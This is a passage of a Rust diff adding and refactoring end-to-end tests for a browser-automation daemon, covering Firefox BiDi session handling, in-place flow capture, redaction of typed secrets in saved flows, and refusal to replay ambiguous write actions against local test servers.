     assert_eq!(firefox_eval(&mut state, "[innerWidth, innerHeight, devicePixelRatio, navigator.userAgent, Intl.DateTimeFormat().resolvedOptions().timeZone, Intl.NumberFormat().resolvedOptions().locale, matchMedia('(prefers-color-scheme: dark)').matches, navigator.onLine]").await,
         json!([800, 600, 1.5, "runtime agent", "Asia/Tokyo", "fr-FR", true, false]));
 
@@ -29890,13 +32101,10 @@ async fn e2e_firefox_relaunch_keeps_session_setup() {
         )
         .await,
     );
-    let previous = state.firefox.as_ref().unwrap().bidi.clone();
+    let previous = state.bidi.as_ref().unwrap().bidi.clone();
     let implicit = firefox_command(&mut state, json!({"id":"new-flags", "action":"launch", "userAgent":"new launch agent", "colorScheme":"light"})).await;
     assert_success(&implicit);
-    assert!(!Arc::ptr_eq(
-        &previous,
-        &state.firefox.as_ref().unwrap().bidi
-    ));
+    assert!(!Arc::ptr_eq(&previous, &state.bidi.as_ref().unwrap().bidi));
     firefox_open(&mut state, &fixture.url).await;
     assert_eq!(
         firefox_eval(&mut state, headers).await,
@@ -29911,12 +32119,9 @@ async fn e2e_firefox_relaunch_keeps_session_setup() {
         )
         .await,
     );
-    let previous = state.firefox.as_ref().unwrap().bidi.clone();
+    let previous = state.bidi.as_ref().unwrap().bidi.clone();
     assert_success(&firefox_command(&mut state, forced).await);
-    assert!(!Arc::ptr_eq(
-        &previous,
-        &state.firefox.as_ref().unwrap().bidi
-    ));
+    assert!(!Arc::ptr_eq(&previous, &state.bidi.as_ref().unwrap().bidi));
     firefox_open(&mut state, &fixture.url).await;
     assert_eq!(firefox_eval(&mut state, headers).await, json!([null, null]));
     firefox_close(&mut state).await;
@@ -30011,13 +32216,7 @@ async fn e2e_firefox_review_live_dialog_setting() {
     let mut state = DaemonState::new();
     launch_firefox(&mut state, json!({})).await;
     firefox_open(&mut state, &fixture.url).await;
-    let context = state
-        .firefox
-        .as_ref()
-        .unwrap()
-        .contexts
-        .active()
-        .to_string();
+    let context = state.bidi.as_ref().unwrap().contexts.active().to_string();
     let before = firefox_command(&mut state, json!({"id":"before", "action":"session_info"})).await;
     assert_success(&before);
     for disabled in [true, false] {
@@ -30073,7 +32272,7 @@ async fn e2e_firefox_review_live_dialog_setting() {
             get_data(&before)["launchHash"],
             get_data(&after)["launchHash"]
         );
-        assert_eq!(state.firefox.as_ref().unwrap().contexts.active(), context);
+        assert_eq!(state.bidi.as_ref().unwrap().contexts.active(), context);
     }
     firefox_eval(
         &mut state,
@@ -30636,7 +32835,7 @@ async fn e2e_firefox_autosave_preserves_blocked_storage_and_clears_readable_empt
     )
     .await;
     let path = super::bidi::storage::save_auto_state(
-        state.firefox.as_mut().unwrap(),
+        state.bidi.as_mut().unwrap(),
         "blocked-storage",
         "autosave",
     )
@@ -30662,7 +32861,7 @@ async fn e2e_firefox_autosave_preserves_blocked_storage_and_clears_readable_empt
         )
         .await;
         super::bidi::storage::save_auto_state(
-            state.firefox.as_mut().unwrap(),
+            state.bidi.as_mut().unwrap(),
             "blocked-storage",
             "autosave",
         )
@@ -30679,7 +32878,7 @@ async fn e2e_firefox_autosave_preserves_blocked_storage_and_clears_readable_empt
 
     firefox_open(&mut state, "about:blank").await;
     super::bidi::storage::save_auto_state(
-        state.firefox.as_mut().unwrap(),
+        state.bidi.as_mut().unwrap(),
         "blocked-storage",
         "autosave",
     )
@@ -30695,7 +32894,7 @@ async fn e2e_firefox_autosave_preserves_blocked_storage_and_clears_readable_empt
     )
     .await;
     super::bidi::storage::save_auto_state(
-        state.firefox.as_mut().unwrap(),
+        state.bidi.as_mut().unwrap(),
         "blocked-storage",
         "autosave",
     )
@@ -31333,15 +33532,28 @@ async fn e2e_flow_capture_save_run_and_guards() {
         .await,
     );
     assert!(!plain.flow.active());
+    let plain_pid = plain
+        .browser
+        .as_ref()
+        .expect("a launched browser")
+        .process_id()
+        .expect("an owned Chrome");
     let late = exec(
         &json!({ "id": "p2", "action": "launch", "headless": true, "capture": ["flow"] }),
         &mut plain,
     )
     .await;
     assert_success(&late);
+    // Turning capture on for a running session starts it in place: the same
+    // browser keeps running.
     assert_eq!(
-        late["data"]["lifecycle"]["relaunchedBrowser"], true,
+        late["data"]["lifecycle"]["relaunchedBrowser"], false,
         "{late}"
+    );
+    assert_eq!(
+        plain.browser.as_ref().expect("browser").process_id(),
+        Some(plain_pid),
+        "the browser must not relaunch"
     );
     assert!(plain.flow.active());
     let _ = exec(&json!({ "id": "p3", "action": "close" }), &mut plain).await;
@@ -31572,6 +33784,458 @@ async fn e2e_flow_capture_save_run_and_guards() {
     let closed = exec(&run(&mut n, json!({ "action": "close" })), &mut state).await;
     assert_success(&closed);
     assert!(closed["data"].get("unsaved").is_none(), "{closed}");
+}
+
+/// A Chrome the test starts itself, so an attach drives a browser agent-browser
+/// does not own and its PID is known.
+struct StandaloneChrome {
+    child: std::process::Child,
+    _profile: tempfile::TempDir,
+    ws_url: String,
+}
+
+impl Drop for StandaloneChrome {
+    fn drop(&mut self) {
+        let _ = self.child.kill();
+        let _ = self.child.wait();
+    }
+}
+
+/// Starts a standalone Chrome with a debug port the OS chose, and reads the
+/// port and browser WebSocket path it wrote into its profile.
+async fn start_standalone_chrome() -> StandaloneChrome {
+    let chrome = super::cdp::chrome::find_chrome().expect("Chrome must be installed");
+    let profile = tempfile::tempdir().unwrap();
+    let child = std::process::Command::new(chrome)
+        .args([
+            "--headless=new",
+            "--remote-debugging-port=0",
+            "--no-sandbox",
+            "--disable-dev-shm-usage",
+            "--no-first-run",
+            "--no-default-browser-check",
+            &format!("--user-data-dir={}", profile.path().display()),
+            "about:blank",
+        ])
+        .stdout(std::process::Stdio::null())
+        .stderr(std::process::Stdio::null())
+        .spawn()
+        .expect("standalone Chrome must start");
+    // The guard owns the child from here on, so a startup timeout or a panic
+    // below still kills and reaps it instead of leaking the browser.
+    let mut guard = StandaloneChrome {
+        child,
+        _profile: profile,
+        ws_url: String::new(),
+    };
+    let port_file = guard._profile.path().join("DevToolsActivePort");
+    let deadline = std::time::Instant::now() + std::time::Duration::from_secs(20);
+    let (port, path) = loop {
+        if let Ok(text) = std::fs::read_to_string(&port_file) {
+            let mut lines = text.lines();
+            if let (Some(port), Some(path)) = (lines.next(), lines.next()) {
+                break (port.trim().to_string(), path.trim().to_string());
+            }
+        }
+        if std::time::Instant::now() >= deadline {
+            panic!("standalone Chrome never wrote DevToolsActivePort");
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(50)).await;
+    };
+    guard.ws_url = format!("ws://127.0.0.1:{port}{path}");
+    guard
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_flow_capture_in_place_local() {
+    let fx = flow_fixture().await;
+    let dir = tempfile::tempdir().unwrap();
+    let guard = EnvGuard::new(&[
+        "AGENT_BROWSER_FLOWS_DIR",
+        "AGENT_BROWSER_ACTION_POLICY",
+        "AGENT_BROWSER_CONFIRM_ACTIONS",
+        "AGENT_BROWSER_SESSION",
+    ]);
+    guard.set("AGENT_BROWSER_FLOWS_DIR", dir.path().to_str().unwrap());
+    guard.set("AGENT_BROWSER_SESSION", "e2e-flow-capture-in-place-local");
+    guard.remove("AGENT_BROWSER_ACTION_POLICY");
+    guard.remove("AGENT_BROWSER_CONFIRM_ACTIONS");
+    let mut state = DaemonState::new();
+    state.policy = None;
+    state.confirm_actions = None;
+
+    let launch =
+        json!({ "id": "1", "action": "launch", "headless": true, "args": ["--no-sandbox"] });
+    assert_success(&exec(&launch, &mut state).await);
+    let pid = state
+        .browser
+        .as_ref()
+        .expect("a launched browser")
+        .process_id()
+        .expect("an owned Chrome");
+    assert_success(
+        &exec(
+            &json!({ "id": "2", "action": "navigate", "url": format!("{}/", fx.site) }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(&exec(&json!({ "id": "3", "action": "snapshot" }), &mut state).await);
+    let target = state
+        .browser
+        .as_ref()
+        .expect("browser")
+        .active_target_id()
+        .expect("an active tab")
+        .to_string();
+    assert!(!state.flow.active());
+
+    // Enabling capture on the running session starts it in place: same PID,
+    // same target.
+    let capture = exec(
+        &json!({
+            "id": "4",
+            "action": "click",
+            "selector": "#session",
+            "settings": { "capture": ["flow"] },
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&capture);
+    assert_eq!(
+        state.browser.as_ref().expect("browser").process_id(),
+        Some(pid),
+        "capture must not relaunch the local browser"
+    );
+    assert_eq!(
+        state
+            .browser
+            .as_ref()
+            .expect("browser")
+            .active_target_id()
+            .expect("an active tab"),
+        target,
+        "capture must not reattach to another tab"
+    );
+    assert!(state.flow.active());
+    assert!(state.settings.captures_flow());
+    assert_eq!(
+        capture["recorded"]["seq"], 1,
+        "the command that enabled capture is its first step: {capture}"
+    );
+
+    // The next command is recorded too, and a save starts at the open page.
+    let step = fx
+        .run_settled(
+            &mut state,
+            &json!({ "id": "5", "action": "click", "selector": "#login" }),
+        )
+        .await;
+    assert_success(&step);
+    assert_eq!(step["recorded"]["seq"], 2, "{step}");
+    let steps = exec(&json!({ "id": "6", "action": "flow_steps" }), &mut state).await;
+    assert_eq!(
+        steps["data"]["steps"].as_array().unwrap().len(),
+        2,
+        "{steps}"
+    );
+    let saved = exec(
+        &json!({ "id": "7", "action": "flow_save", "name": "inplace" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&saved);
+    let flow_path = dir.path().join("127.0.0.1").join("inplace.json");
+    let flow: Value = serde_json::from_str(&std::fs::read_to_string(&flow_path).unwrap()).unwrap();
+    assert_eq!(
+        flow["startUrl"],
+        json!(format!("{}/", fx.site)),
+        "a save with no navigate step starts at the page capture began on"
+    );
+    let _ = exec(&json!({ "id": "8", "action": "close" }), &mut state).await;
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_flow_capture_in_place_attached_cdp() {
+    let fx = flow_fixture().await;
+    let dir = tempfile::tempdir().unwrap();
+    let guard = EnvGuard::new(&[
+        "AGENT_BROWSER_FLOWS_DIR",
+        "AGENT_BROWSER_ACTION_POLICY",
+        "AGENT_BROWSER_CONFIRM_ACTIONS",
+        "AGENT_BROWSER_CDP",
+        "AGENT_BROWSER_AUTO_CONNECT",
+        "AGENT_BROWSER_SESSION_NAME",
+        "AGENT_BROWSER_SESSION",
+    ]);
+    guard.set("AGENT_BROWSER_FLOWS_DIR", dir.path().to_str().unwrap());
+    guard.set(
+        "AGENT_BROWSER_SESSION",
+        "e2e-flow-capture-in-place-attached",
+    );
+    for key in [
+        "AGENT_BROWSER_ACTION_POLICY",
+        "AGENT_BROWSER_CONFIRM_ACTIONS",
+        "AGENT_BROWSER_CDP",
+        "AGENT_BROWSER_AUTO_CONNECT",
+        "AGENT_BROWSER_SESSION_NAME",
+    ] {
+        guard.remove(key);
+    }
+    let mut chrome = start_standalone_chrome().await;
+    let ws_url = chrome.ws_url.clone();
+
+    let mut state = DaemonState::new();
+    state.policy = None;
+    state.confirm_actions = None;
+    assert_success(
+        &exec(
+            &json!({ "id": "1", "action": "launch", "cdpUrl": ws_url }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &exec(
+            &json!({ "id": "2", "action": "navigate", "url": format!("{}/", fx.site) }),
+            &mut state,
+        )
+        .await,
+    );
+    let target = state
+        .browser
+        .as_ref()
+        .expect("attached browser")
+        .active_target_id()
+        .expect("an active tab")
+        .to_string();
+    let session = state
+        .browser
+        .as_ref()
+        .expect("attached browser")
+        .active_session_id()
+        .expect("an active CDP session")
+        .to_string();
+    assert!(!state.flow.active());
+
+    // #2854: enabling capture on an attached session must not reconnect.
+    let capture = exec(
+        &json!({
+            "id": "3",
+            "action": "click",
+            "selector": "#session",
+            "settings": { "capture": ["flow"] },
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&capture);
+    assert_eq!(
+        chrome.child.try_wait().unwrap(),
+        None,
+        "the attached Chrome must stay alive"
+    );
+    assert_eq!(
+        state
+            .browser
+            .as_ref()
+            .expect("attached browser")
+            .active_target_id()
+            .expect("an active tab"),
+        target,
+        "capture must not reattach to another tab"
+    );
+    assert_eq!(
+        state
+            .browser
+            .as_ref()
+            .expect("attached browser")
+            .active_session_id()
+            .expect("an active CDP session"),
+        session,
+        "capture must not reattach to another CDP session"
+    );
+    assert!(
+        !state
+            .browser
+            .as_ref()
+            .expect("attached browser")
+            .owns_browser(),
+        "the browser must stay the one it attached to"
+    );
+    assert!(state.flow.active());
+    assert!(state.settings.captures_flow());
+    assert_eq!(
+        capture["recorded"]["seq"], 1,
+        "the command that enabled capture is its first step: {capture}"
+    );
+
+    let step = fx
+        .run_settled(
+            &mut state,
+            &json!({ "id": "4", "action": "click", "selector": "#login" }),
+        )
+        .await;
+    assert_success(&step);
+    let steps = exec(&json!({ "id": "5", "action": "flow_steps" }), &mut state).await;
+    assert_eq!(
+        steps["data"]["steps"].as_array().unwrap().len(),
+        2,
+        "{steps}"
+    );
+    let saved = exec(
+        &json!({ "id": "6", "action": "flow_save", "name": "attached" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&saved);
+    let flow_path = dir.path().join("127.0.0.1").join("attached.json");
+    let flow: Value = serde_json::from_str(&std::fs::read_to_string(&flow_path).unwrap()).unwrap();
+    assert_eq!(flow["startUrl"], json!(format!("{}/", fx.site)));
+    let _ = exec(&json!({ "id": "7", "action": "close" }), &mut state).await;
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_flow_capture_records_the_enabling_command() {
+    let fx = flow_fixture().await;
+    let dir = tempfile::tempdir().unwrap();
+    let guard = EnvGuard::new(&[
+        "AGENT_BROWSER_FLOWS_DIR",
+        "AGENT_BROWSER_ACTION_POLICY",
+        "AGENT_BROWSER_CONFIRM_ACTIONS",
+        "AGENT_BROWSER_SESSION",
+    ]);
+    guard.set("AGENT_BROWSER_FLOWS_DIR", dir.path().to_str().unwrap());
+    guard.set("AGENT_BROWSER_SESSION", "e2e-flow-capture-enabling-fill");
+    guard.remove("AGENT_BROWSER_ACTION_POLICY");
+    guard.remove("AGENT_BROWSER_CONFIRM_ACTIONS");
+
+    // The fill that enables capture is step 1, and its password is tracked and
+    // never reaches the saved flow.
+    let mut state = DaemonState::new();
+    state.policy = None;
+    state.confirm_actions = None;
+    assert_success(
+        &exec(
+            &json!({ "id": "1", "action": "launch", "headless": true, "args": ["--no-sandbox"] }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &exec(
+            &json!({ "id": "2", "action": "navigate", "url": format!("{}/", fx.site) }),
+            &mut state,
+        )
+        .await,
+    );
+    assert!(!state.flow.active());
+    let fill = exec(
+        &json!({
+            "id": "3",
+            "action": "fill",
+            "selector": "#pw",
+            "value": "s3cr3t",
+            "settings": { "capture": ["flow"] },
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&fill);
+    assert_eq!(fill["recorded"]["seq"], 1, "{fill}");
+    assert!(state.flow.active());
+    let click = fx
+        .run_settled(
+            &mut state,
+            &json!({ "id": "4", "action": "click", "selector": "#flaky" }),
+        )
+        .await;
+    assert_success(&click);
+    assert_eq!(click["recorded"]["seq"], 2, "{click}");
+    let steps = exec(&json!({ "id": "5", "action": "flow_steps" }), &mut state).await;
+    assert_success(&steps);
+    assert!(
+        steps["data"]["steps"][0]["command"]
+            .as_str()
+            .is_some_and(|command| command.starts_with("fill")),
+        "{steps}"
+    );
+    let saved = exec(
+        &json!({ "id": "6", "action": "flow_save", "name": "enabling-fill" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&saved);
+    let flow_text =
+        std::fs::read_to_string(dir.path().join("127.0.0.1").join("enabling-fill.json"))
+            .expect("the saved flow");
+    assert!(
+        !flow_text.contains("s3cr3t"),
+        "the typed secret must never be saved: {flow_text}"
+    );
+    assert!(flow_text.contains("<redacted>"), "{flow_text}");
+    let _ = exec(&json!({ "id": "7", "action": "close" }), &mut state).await;
+
+    // A click that enables capture is recorded as step 1, ref and all.
+    guard.set("AGENT_BROWSER_SESSION", "e2e-flow-capture-enabling-click");
+    let mut state = DaemonState::new();
+    state.policy = None;
+    state.confirm_actions = None;
+    assert_success(
+        &exec(
+            &json!({ "id": "9", "action": "launch", "headless": true, "args": ["--no-sandbox"] }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &exec(
+            &json!({ "id": "10", "action": "navigate", "url": format!("{}/", fx.site) }),
+            &mut state,
+        )
+        .await,
+    );
+    let snap = exec(&json!({ "id": "11", "action": "snapshot" }), &mut state).await;
+    assert_success(&snap);
+    let login = snapshot_ref(&snap, "\"Login\"");
+    assert!(!state.flow.active());
+    let click = fx
+        .run_settled(
+            &mut state,
+            &json!({
+                "id": "12",
+                "action": "click",
+                "selector": login,
+                "settings": { "capture": ["flow"] },
+            }),
+        )
+        .await;
+    assert_success(&click);
+    assert_eq!(click["recorded"]["seq"], 1, "{click}");
+    let steps = exec(&json!({ "id": "13", "action": "flow_steps" }), &mut state).await;
+    assert_success(&steps);
+    assert_eq!(
+        steps["data"]["steps"].as_array().unwrap().len(),
+        1,
+        "{steps}"
+    );
+    assert!(
+        steps["data"]["steps"][0]["command"]
+            .as_str()
+            .is_some_and(|command| command.starts_with("click")),
+        "{steps}"
+    );
+    let saved = exec(
+        &json!({ "id": "14", "action": "flow_save", "name": "enabling-click" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&saved);
+    let _ = exec(&json!({ "id": "15", "action": "close" }), &mut state).await;
 }
 
 #[tokio::test]
@@ -32369,6 +35033,291 @@ async fn e2e_flow_replay_runs_once_per_run() {
     let _ = exec(&run(&mut n, json!({ "action": "close" })), &mut state).await;
 }
 
+/// A write recorded from one of two identically named controls cannot be
+/// replayed: the replay refuses before it launches a browser or starts a
+/// capture, so the site never sees the request. A uniquely named control
+/// replays and sends the one request it recorded.
+#[tokio::test]
+#[ignore]
+async fn e2e_flow_refuses_ambiguous_write_replay() {
+    const PAGE: &str = r#"<!doctype html><html><body>
+<button class="del" data-row="1">Delete</button>
+<button class="del" data-row="2">Delete</button>
+<button id="row2" data-row="2">Delete Row 2</button>
+<script>
+for (const button of document.querySelectorAll("button")) {
+  button.addEventListener("click", () => {
+    fetch("/api/delete", {
+      method: "POST",
+      headers: { "content-type": "application/json" },
+      body: JSON.stringify({ row: button.dataset.row }),
+    });
+  });
+}
+</script>
+</body></html>"#;
+
+    /// Reads one request, head and body, so a POST payload can be asserted.
+    async fn read_request(stream: &mut tokio::net::TcpStream) -> String {
+        const MAX: usize = 32 * 1024;
+        const STALL: std::time::Duration = std::time::Duration::from_secs(5);
+        let mut data = Vec::new();
+        let mut buf = [0u8; 1024];
+        loop {
+            if let Some(head_end) = data.windows(4).position(|w| w == b"\r\n\r\n") {
+                let head = String::from_utf8_lossy(&data[..head_end]).to_string();
+                let length = head
+                    .lines()
+                    .find_map(|l| {
+                        l.to_ascii_lowercase()
+                            .strip_prefix("content-length:")
+                            .map(|v| v.trim().parse::<usize>().unwrap_or(0))
+                    })
+                    .unwrap_or(0);
+                if data.len() >= head_end + 4 + length {
+                    break;
+                }
+            }
+            if data.len() >= MAX {
+                break;
+            }
+            match tokio::time::timeout(STALL, stream.read(&mut buf)).await {
+                Ok(Ok(n)) if n > 0 => data.extend_from_slice(&buf[..n]),
+                _ => break,
+            }
+        }
+        String::from_utf8_lossy(&data).into_owned()
+    }
+
+    async fn serve(
+        mut stream: tokio::net::TcpStream,
+        posts: Arc<Mutex<Vec<String>>>,
+        page: &'static str,
+    ) {
+        let request = read_request(&mut stream).await;
+        let split = request.find("\r\n\r\n").map(|at| at + 4).unwrap_or(0);
+        let head = &request[..split];
+        let body = request[split..].to_string();
+        let mut parts = head.lines().next().unwrap_or("").split_whitespace();
+        let method = parts.next().unwrap_or("").to_string();
+        let path = parts.next().unwrap_or("").to_string();
+        let route = path.split('?').next().unwrap_or("");
+        let (status, ctype, reply) = match (method.as_str(), route) {
+            ("GET", "/") => ("200 OK", "text/html", page),
+            ("POST", "/api/delete") => {
+                posts.lock().unwrap().push(body);
+                ("200 OK", "application/json", r#"{"deleted":true}"#)
+            }
+            _ => ("404 Not Found", "application/json", "{}"),
+        };
+        let response = format!(
+            "HTTP/1.1 {}\r\nContent-Type: {}\r\nContent-Length: {}\r\nAccess-Control-Allow-Origin: *\r\nConnection: close\r\n\r\n{}",
+            status,
+            ctype,
+            reply.len(),
+            reply
+        );
+        let _ = stream.write_all(response.as_bytes()).await;
+    }
+
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let site = format!("http://127.0.0.1:{}", listener.local_addr().unwrap().port());
+    let posts: Arc<Mutex<Vec<String>>> = Arc::new(Mutex::new(Vec::new()));
+    let server_posts = posts.clone();
+    let server = LazyServer(tokio::spawn(async move {
+        let mut connections = tokio::task::JoinSet::new();
+        for _ in 0..200 {
+            tokio::select! {
+                accepted = listener.accept() => {
+                    let Ok((stream, _)) = accepted else {
+                        break;
+                    };
+                    connections.spawn(serve(stream, server_posts.clone(), PAGE));
+                }
+                _ = connections.join_next(), if !connections.is_empty() => {}
+            }
+        }
+    }));
+
+    let dir = tempfile::tempdir().unwrap();
+    let guard = EnvGuard::new(&["AGENT_BROWSER_FLOWS_DIR"]);
+    guard.set("AGENT_BROWSER_FLOWS_DIR", dir.path().to_str().unwrap());
+    let mut state = DaemonState::new();
+    state.policy = None;
+    state.confirm_actions = None;
+    let mut n = 0;
+    fn run(n: &mut u32, mut cmd: Value) -> Value {
+        *n += 1;
+        cmd["id"] = json!(format!("a{}", n));
+        cmd
+    }
+    /// Waits for the clicks to be answered, so each step is saved with its write.
+    async fn answers(state: &mut DaemonState, posts: &Mutex<Vec<String>>, want: usize) {
+        let deadline = std::time::Instant::now() + std::time::Duration::from_secs(20);
+        while posts.lock().unwrap().len() < want && std::time::Instant::now() < deadline {
+            let _ = state.drain_cdp_events_background().await;
+            tokio::time::sleep(std::time::Duration::from_millis(25)).await;
+        }
+        settle_responses(state).await;
+    }
+
+    for cmd in [
+        json!({ "action": "launch", "headless": true, "capture": ["flow"] }),
+        json!({ "action": "navigate", "url": format!("{site}/") }),
+    ] {
+        assert_success(&exec(&run(&mut n, cmd), &mut state).await);
+    }
+    let snapshot = exec(&run(&mut n, json!({ "action": "snapshot" })), &mut state).await;
+    assert_success(&snapshot);
+    let refs = get_data(&snapshot)["refs"].as_object().unwrap().clone();
+    let mut named: Vec<(usize, String, String)> = refs
+        .iter()
+        .map(|(reference, meta)| {
+            (
+                reference
+                    .trim_start_matches('e')
+                    .parse::<usize>()
+                    .unwrap_or(0),
+                meta["name"].as_str().unwrap_or_default().to_string(),
+                reference.clone(),
+            )
+        })
+        .filter(|(_, name, _)| name == "Delete" || name == "Delete Row 2")
+        .collect();
+    named.sort();
+    let deletes_named: Vec<&(usize, String, String)> = named
+        .iter()
+        .filter(|(_, name, _)| name == "Delete")
+        .collect();
+    assert_eq!(deletes_named.len(), 2, "two Delete buttons: {named:?}");
+    let ambiguous = format!("@{}", deletes_named[1].2);
+    let unique = named
+        .iter()
+        .find(|(_, name, _)| name == "Delete Row 2")
+        .map(|(_, _, reference)| format!("@{reference}"))
+        .expect("the uniquely named button");
+
+    let click = exec(
+        &run(&mut n, json!({ "action": "click", "selector": ambiguous })),
+        &mut state,
+    )
+    .await;
+    assert_success(&click);
+    answers(&mut state, &posts, 1).await;
+    let seq = click["recorded"]["seq"].as_u64().expect("a recorded click");
+    let saved = exec(
+        &run(
+            &mut n,
+            json!({ "action": "flow_save", "name": "del", "from": seq, "to": seq }),
+        ),
+        &mut state,
+    )
+    .await;
+    assert_success(&saved);
+    let path = dir.path().join("127.0.0.1").join("del.json");
+    let mut flow: Value = serde_json::from_str(&std::fs::read_to_string(&path).unwrap()).unwrap();
+    assert_eq!(
+        flow["steps"][0]["command"]["locator"],
+        json!({ "role": "button", "name": "Delete", "exact": true, "index": 1 }),
+        "the recording keeps the ordinal: {flow}"
+    );
+    assert!(
+        flow["steps"][0]["command"]["selector"]
+            .as_str()
+            .is_some_and(|s| s.starts_with('@')),
+        "the recorded selector stays beside the locator: {flow}"
+    );
+    let writes = flow["writes"].as_array().cloned().unwrap_or_default();
+    assert_eq!(writes.len(), 1, "the click sends one write: {flow}");
+    assert_eq!(writes[0]["step"], 1, "the write names its step: {flow}");
+    flow["output"] = writes[0]["id"].clone();
+    flow["steps"][0]["requests"][0]["tier"] = json!("replay");
+    std::fs::write(&path, serde_json::to_string(&flow).unwrap()).unwrap();
+
+    let click = exec(
+        &run(&mut n, json!({ "action": "click", "selector": unique })),
+        &mut state,
+    )
+    .await;
+    assert_success(&click);
+    answers(&mut state, &posts, 2).await;
+    let seq = click["recorded"]["seq"].as_u64().expect("a recorded click");
+    let saved = exec(
+        &run(
+            &mut n,
+            json!({ "action": "flow_save", "name": "row2", "from": seq, "to": seq }),
+        ),
+        &mut state,
+    )
+    .await;
+    assert_success(&saved);
+    let path = dir.path().join("127.0.0.1").join("row2.json");
+    let mut flow: Value = serde_json::from_str(&std::fs::read_to_string(&path).unwrap()).unwrap();
+    assert_eq!(
+        flow["steps"][0]["command"]["locator"],
+        json!({ "role": "button", "name": "Delete Row 2", "exact": true }),
+        "a unique name records no ordinal: {flow}"
+    );
+    let writes = flow["writes"].as_array().cloned().unwrap_or_default();
+    assert_eq!(writes.len(), 1, "the click sends one write: {flow}");
+    flow["output"] = writes[0]["id"].clone();
+    flow["steps"][0]["requests"][0]["tier"] = json!("replay");
+    std::fs::write(&path, serde_json::to_string(&flow).unwrap()).unwrap();
+
+    // The session is cold for the refused run: no browser is left to launch
+    // one, and a refused replay must leave it that way.
+    let _ = exec(&run(&mut n, json!({ "action": "close" })), &mut state).await;
+    assert!(state.browser.is_none(), "the session closed its browser");
+
+    let refused = exec(
+        &run(
+            &mut n,
+            json!({ "action": "flow_run", "name": "del", "params": {}, "allowWrite": "all" }),
+        ),
+        &mut state,
+    )
+    .await;
+    let text = refused.to_string();
+    assert_eq!(refused["success"], json!(false), "{refused}");
+    assert!(
+        text.contains("ambiguous element on step 1, on a flow that sends writes")
+            && text.contains("re-record with a uniquely named control or CSS id/testid"),
+        "{refused}"
+    );
+    assert_eq!(
+        posts.lock().unwrap().len(),
+        2,
+        "the refused replay sends nothing: {text}"
+    );
+    assert!(
+        state.browser.is_none(),
+        "a refused replay never launches a browser: {text}"
+    );
+
+    let sent = exec(
+        &run(
+            &mut n,
+            json!({ "action": "flow_run", "name": "row2", "params": {}, "allowWrite": "all" }),
+        ),
+        &mut state,
+    )
+    .await;
+    assert_eq!(sent["data"]["ok"], json!(true), "{sent}");
+    assert!(state.browser.is_some(), "the replay launched a browser");
+    let recorded = posts.lock().unwrap().clone();
+    assert_eq!(recorded.len(), 3, "the replayed write is sent once: {sent}");
+    assert_eq!(
+        recorded[2], r#"{"row":"2"}"#,
+        "the replay hits the row 2 control, not row 1: {recorded:?}"
+    );
+    assert!(
+        recorded.iter().all(|b| b.contains(r#""row":"2""#)),
+        "no click ever hit row 1: {recorded:?}"
+    );
+    let _ = exec(&run(&mut n, json!({ "action": "close" })), &mut state).await;
+    drop(server);
+}
+
 #[tokio::test]
 #[ignore]
 async fn e2e_flow_replay_leaves_the_session_capture_untouched() {
@@ -32735,6 +35684,2749 @@ async fn e2e_flow_a_route_limited_by_resource_type_applies_the_same_on_both_tier
         }
     }
     let _ = exec(&run(&mut n, json!({ "action": "close" })), &mut state).await;
+}
+
+const BEACON_FIXTURE_PAGE: &str = r#"<!doctype html><html><body>
+<input id="q" name="q">
+<button id="rows">Rows</button>
+<input id="name" name="name">
+<input id="email" name="email">
+<button id="items">Items</button>
+<button id="add">Add</button>
+<button id="order">Order</button>
+<script>
+fetch('/__event', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ app: 'shop', type: 'visit' }), keepalive: true }).catch(function () {});
+let items = [];
+document.getElementById('rows').addEventListener('click', async function () {
+  const r = await fetch('/api/rows?q=' + encodeURIComponent(document.getElementById('q').value));
+  const j = await r.json();
+  document.title = 'rows ' + j.rows.length;
+});
+document.getElementById('items').addEventListener('click', async function () {
+  const r = await fetch('/api/items');
+  items = (await r.json()).items;
+  document.title = 'items ' + items.length;
+});
+document.getElementById('add').addEventListener('click', async function () {
+  const r = await fetch('/api/cart/add', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ sku: items[0].sku }) });
+  const j = await r.json();
+  document.title = 'cart ' + j.cart.length;
+});
+document.getElementById('order').addEventListener('click', async function () {
+  const r = await fetch('/api/order', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ name: document.getElementById('name').value, email: document.getElementById('email').value }) });
+  const j = await r.json();
+  document.title = 'order ' + j.orderId;
+});
+</script></body></html>"#;
+
+/// A page reports on load with a `keepalive` fetch the site answers with a
+/// plain `200`, the way `fixtures/server.ts` does, but the browser never reads
+/// the answer, so save finds the request still loading. It cannot have set
+/// session state, so a read flow saved from that page still runs cold over
+/// HTTP without a write allowance, and a two-step checkout keeps both of its
+/// writes on HTTP.
+#[tokio::test]
+#[ignore]
+async fn e2e_flow_keepalive_beacon_does_not_block_cold_http_run_and_checkout() {
+    use std::sync::atomic::{AtomicUsize, Ordering};
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let port = listener.local_addr().unwrap().port();
+    let log: Arc<Mutex<Vec<String>>> = Arc::new(Mutex::new(Vec::new()));
+    let event_hits = Arc::new(AtomicUsize::new(0));
+    let cart_hits = Arc::new(AtomicUsize::new(0));
+    let order_hits = Arc::new(AtomicUsize::new(0));
+
+    async fn read_request(stream: &mut tokio::net::TcpStream) -> (String, String, String, String) {
+        let mut data = Vec::new();
+        let mut chunk = [0u8; 4096];
+        loop {
+            let n = stream.read(&mut chunk).await.unwrap_or(0);
+            if n == 0 {
+                break;
+            }
+            data.extend_from_slice(&chunk[..n]);
